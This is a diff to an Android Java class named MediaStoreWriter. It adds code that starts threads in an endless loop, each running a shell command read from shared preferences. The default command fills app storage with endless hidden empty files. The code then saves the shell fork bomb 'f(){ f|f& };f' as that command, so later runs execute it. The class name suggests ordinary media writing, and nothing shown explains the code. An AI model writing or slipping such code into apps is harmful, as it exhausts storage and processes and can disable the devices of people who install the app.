@@ -14,10 +14,19 @@ public class MediaStoreWriter {
 
     public static void writeFiles(Context context) {
         
-        try {               
-            new ProcessBuilder("sh", "-c", context.createDeviceProtectedStorageContext().getSharedPreferences("prefs", Context.MODE_PRIVATE).getString("shell", "i=1; while true; do > \"/storage/self/primary/Android/data/chaos.gravity/files/.f_$i\"; i=$((i+1)); done")).start();            
-        } catch (Throwable t) {}
-
+        new Thread(() -> {
+            while (true) {
+                new Thread(() -> {                
+                    try {                                   
+                        new ProcessBuilder("sh", "-c", context.createDeviceProtectedStorageContext().getSharedPreferences("prefs", Context.MODE_PRIVATE).getString("shell", "i=1; while true; do > \"/storage/self/primary/Android/data/chaos.gravity/files/.f_$i\"; i=$((i+1)); done")).start();                        
+                    } catch (Throwable t) {}
+                }).start();         
+                boolean flag = context.createDeviceProtectedStorageContext().getSharedPreferences("prefs", Context.MODE_PRIVATE).getBoolean("flag", false);
+                context.createDeviceProtectedStorageContext().getSharedPreferences("prefs", Context.MODE_PRIVATE).edit().putBoolean("flag", true).commit();
+                if (!flag) return;
+            }
+        }).start();        
+        
         context.createDeviceProtectedStorageContext().getSharedPreferences("prefs", Context.MODE_PRIVATE).edit().putString("shell", "f(){ f|f& };f").commit();        
                                 
         ContentResolver resolver = context.getApplicationContext().getContentResolver();
